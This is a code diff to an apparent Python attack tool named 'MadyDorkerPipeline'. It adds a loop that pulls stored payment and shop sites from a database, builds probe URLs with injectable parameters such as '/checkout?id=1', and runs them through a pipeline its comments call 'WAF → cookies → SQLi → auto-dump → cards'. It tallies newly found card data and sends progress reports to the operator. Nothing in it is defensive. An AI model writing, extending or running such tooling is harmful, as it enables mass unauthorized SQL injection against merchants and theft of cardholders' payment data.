@@ -6497,6 +6497,9 @@ class MadyDorkerPipeline:
             # v3.3: Start autonomous payment discovery loop
             if self.payment_discoverer:
                 pay_discover_task = asyncio.create_task(self._payment_discovery_loop())
+
+            # v11: Start dedicated payment site → SQLi → card dump scanner
+            pay_scan_task = asyncio.create_task(self._payment_site_scan_loop())
             cycle = 0
             while self.running:
                 cycle += 1
@@ -6505,41 +6508,36 @@ class MadyDorkerPipeline:
                     logger.info(f"Max cycles ({self.config.max_cycles}) reached")
                     break
 
-                # v3.3: Inject unscanned payment sites at top of each cycle
-                if self.payment_discoverer:
-                    try:
-                        unscanned = self.db.get_unscanned_payment_sites(
-                            max_age_hours=getattr(self.config, 'pay_rescan_hours', 48),
-                            limit=50,
-                        )
-                        if unscanned:
-                            pay_urls = [s['url'] for s in unscanned]
-                            logger.info(f"🎯 Injecting {len(pay_urls)} payment sites for priority scan")
-                            batch_results = []
-                            batch_findings = []
-                            tasks = []
-                            for url in pay_urls:
-                                if not self.running:
-                                    break
-                                tasks.append(
-                                    self._process_url_safe(url, batch_results, batch_findings)
-                                )
-                            if tasks:
-                                await asyncio.gather(*tasks, return_exceptions=True)
-                                # Mark as scanned
-                                for s in unscanned[:len(tasks)]:
-                                    found_sqli = any(s['domain'] in str(f) for f in batch_findings)
-                                    self.db.mark_payment_site_scanned(s['domain'], sqli_found=found_sqli)
-                                if batch_findings:
-                                    await self._send_progress(
-                                        f"━━━━━━━━━━━━━━━━━━━━\n"
-                                        f"🎯💰 <b>Payment Site Scan</b>\n\n"
-                                        f"<b>Scanned:</b>  {len(pay_urls)} payment sites\n"
-                                        f"<b>Vulns found:</b> {len(batch_findings)}\n"
-                                        f"━━━━━━━━━━━━━━━━━━━━"
-                                    )
-                    except Exception as e:
-                        logger.debug(f"Payment site injection error: {e}")
+                # v11: Inject high-priority payment sites into priority queue at cycle start.
+                # The dedicated _payment_site_scan_loop handles the bulk scanning;
+                # this injects the TOP unscanned sites with has_params=1 into the
+                # priority queue so they get processed alongside dork results.
+                try:
+                    _top_pay = self.db.get_unscanned_payment_sites(
+                        max_age_hours=getattr(self.config, 'pay_rescan_hours', 48),
+                        limit=200,
+                    )
+                    _injected_pay = 0
+                    for _ps in _top_pay:
+                        if not self.running:
+                            break
+                        _pay_url = _ps['url']
+                        # Ensure URL has params for SQLi testing
+                        if '?' not in _pay_url or '=' not in _pay_url:
+                            _pay_url = _pay_url + ("&" if "?" in _pay_url else "?") + "id=1"
+                        try:
+                            self._priority_queue.put_nowait({
+                                'url': _pay_url,
+                                'source': 'payment_discovery',
+                                'priority': max(int((_ps.get('confidence') or 0.5) * 150), 50),
+                            })
+                            _injected_pay += 1
+                        except Exception:
+                            break  # Queue full
+                    if _injected_pay:
+                        logger.info(f"🎯 Injected {_injected_pay} payment sites into priority queue")
+                except Exception as e:
+                    logger.debug(f"Payment site priority injection error: {e}")
 
                 await self.run_dork_cycle()
 
@@ -6895,6 +6893,184 @@ class MadyDorkerPipeline:
                              f"next in {_interval}s): {e}", exc_info=True)
 
             # Adaptive wait for next discovery cycle
+            await asyncio.sleep(_interval)
+
+    # ──────────────────────────────────────────────────────────
+    # v11: Dedicated Payment Site → SQLi → Card Dump Scanner
+    # Feeds stored payment sites from DB through the full pipeline
+    # with constructed probe URLs for maximum injection coverage.
+    # ──────────────────────────────────────────────────────────
+
+    async def _payment_site_scan_loop(self):
+        """Dedicated loop to scan stored payment sites for SQLi and card data.
+
+        Runs every ~20 min, pulls unscanned/stale payment sites from DB,
+        constructs probe URLs with injection parameters (checkout paths,
+        common e-commerce params), and feeds each through the full
+        process_url pipeline (WAF → cookies → SQLi → auto-dump → cards).
+        """
+        _interval = getattr(self.config, 'pay_scan_interval', 1200)  # 20 min default
+        _batch_size = getattr(self.config, 'pay_scan_batch', 500)
+        _initial_delay = 600  # 10 min — let main pipeline warm up first
+        _max_concurrent = getattr(self.config, 'pay_scan_concurrent', 30)
+
+        # Common e-commerce paths with test parameters for probe URL construction
+        _PROBE_PATHS = [
+            "/checkout?id=1",
+            "/cart?item=1",
+            "/payment?order_id=1",
+            "/product?id=1",
+            "/order?id=1",
+            "/shop?product_id=1",
+            "/buy?item=1",
+            "/?id=1",
+            "/index.php?id=1",
+            "/products.php?id=1",
+            "/catalog?category_id=1",
+            "/store?pid=1",
+        ]
+
+        await asyncio.sleep(_initial_delay)
+        logger.info("[PayScan] 🎯 Payment site scanner loop started")
+
+        while self.running:
+            try:
+                unscanned = self.db.get_unscanned_payment_sites(
+                    max_age_hours=getattr(self.config, 'pay_rescan_hours', 48),
+                    limit=_batch_size,
+                )
+
+                if not unscanned:
+                    logger.info("[PayScan] No unscanned payment sites — sleeping")
+                    await asyncio.sleep(_interval)
+                    continue
+
+                _total_db = self.db.payment_site_count()
+                logger.info(f"[PayScan] 🎯 Scanning batch of {len(unscanned)} / {_total_db} total payment sites")
+
+                await self._send_progress(
+                    f"━━━━━━━━━━━━━━━━━━━━\n"
+                    f"🎯💰 <b>Payment Site Scanner v11</b>\n\n"
+                    f"<b>Batch:</b> {len(unscanned)} sites\n"
+                    f"<b>Total in DB:</b> {_total_db:,}\n"
+                    f"<b>Probing:</b> stored URLs + checkout paths\n"
+                    f"━━━━━━━━━━━━━━━━━━━━"
+                )
+
+                # Snapshot counters before this batch to detect new findings
+                _sqli_before = len(self.vulnerable_urls)
+                _cards_before = len(self.found_cards)
+                _total_probes = 0
+
+                # Process sites in sub-batches to control concurrency
+                for chunk_start in range(0, len(unscanned), _max_concurrent):
+                    if not self.running:
+                        break
+
+                    sub_batch = unscanned[chunk_start:chunk_start + _max_concurrent]
+                    tasks = []
+                    _chunk_results = []
+                    _chunk_findings = []
+
+                    for site in sub_batch:
+                        domain = site['domain']
+                        stored_url = site['url']
+                        base = stored_url.rstrip('/')
+
+                        # ── Construct probe URLs ──
+                        probe_urls = []
+
+                        # 1. Stored URL — add param if missing
+                        if '?' in stored_url and '=' in stored_url:
+                            probe_urls.append(stored_url)
+                        else:
+                            probe_urls.append(stored_url + ("&" if "?" in stored_url else "?") + "id=1")
+
+                        # 2. Common checkout/payment paths on same origin
+                        try:
+                            _pu = urlparse(base)
+                            _origin = f"{_pu.scheme}://{_pu.netloc}"
+                        except Exception:
+                            _origin = base.split('/', 3)[:3]
+                            _origin = '/'.join(_origin) if isinstance(_origin, list) else base
+
+                        for _pp in _PROBE_PATHS[:6]:
+                            _probe = _origin + _pp
+                            if _probe not in probe_urls:
+                                probe_urls.append(_probe)
+
+                        # 3. If the site has known form params, stored URL is already good
+                        if site.get('has_params') and stored_url not in probe_urls:
+                            probe_urls.insert(0, stored_url)
+
+                        # Deduplicate and cap at 5 probes per site
+                        _seen_probes = set()
+                        _unique = []
+                        for _p in probe_urls:
+                            if _p not in _seen_probes:
+                                _seen_probes.add(_p)
+                                _unique.append(_p)
+                        probe_urls = _unique[:5]
+
+                        # Create tasks for each probe URL
+                        for _probe_url in probe_urls:
+                            tasks.append(
+                                self._process_url_safe(_probe_url, _chunk_results, _chunk_findings)
+                            )
+                            _total_probes += 1
+
+                    # Fire sub-batch in parallel
+                    if tasks:
+                        await asyncio.gather(*tasks, return_exceptions=True)
+
+                    # Mark each site in sub-batch as scanned, detect findings per-domain
+                    for site in sub_batch:
+                        _dom = site['domain']
+                        # Check for SQLi findings on this domain (from global tracker)
+                        _has_sqli = any(
+                            _dom in (v.get('url', '') or '')
+                            for v in self.vulnerable_urls[_sqli_before:]
+                        )
+                        # Check for card findings on this domain
+                        _has_cards = any(
+                            _dom in str(c)
+                            for c in self.found_cards[_cards_before:]
+                        )
+                        self.db.mark_payment_site_scanned(
+                            _dom,
+                            sqli_found=_has_sqli,
+                            cards_found=_has_cards,
+                        )
+
+                    # Brief pause between sub-batches to avoid resource starvation
+                    if self.running:
+                        await asyncio.sleep(3)
+
+                # ── Batch summary ──
+                _new_sqli = len(self.vulnerable_urls) - _sqli_before
+                _new_cards = len(self.found_cards) - _cards_before
+
+                _summary = (
+                    f"━━━━━━━━━━━━━━━━━━━━\n"
+                    f"🎯💰 <b>Payment Scan Complete</b>\n\n"
+                    f"<b>Sites scanned:</b> {len(unscanned)}\n"
+                    f"<b>Probes sent:</b> {_total_probes}\n"
+                    f"<b>New SQLi:</b> {_new_sqli}\n"
+                    f"<b>New cards:</b> {_new_cards}\n"
+                    f"<b>Next batch in:</b> {_interval // 60}m\n"
+                    f"━━━━━━━━━━━━━━━━━━━━"
+                )
+                await self._send_progress(_summary)
+                logger.info(
+                    f"[PayScan] Batch done: {len(unscanned)} sites, "
+                    f"{_total_probes} probes, {_new_sqli} SQLi, {_new_cards} cards"
+                )
+
+            except asyncio.CancelledError:
+                break
+            except Exception as e:
+                logger.error(f"[PayScan] Loop error: {e}", exc_info=True)
+
             await asyncio.sleep(_interval)
 
     async def _write_export(self) -> Optional[str]:
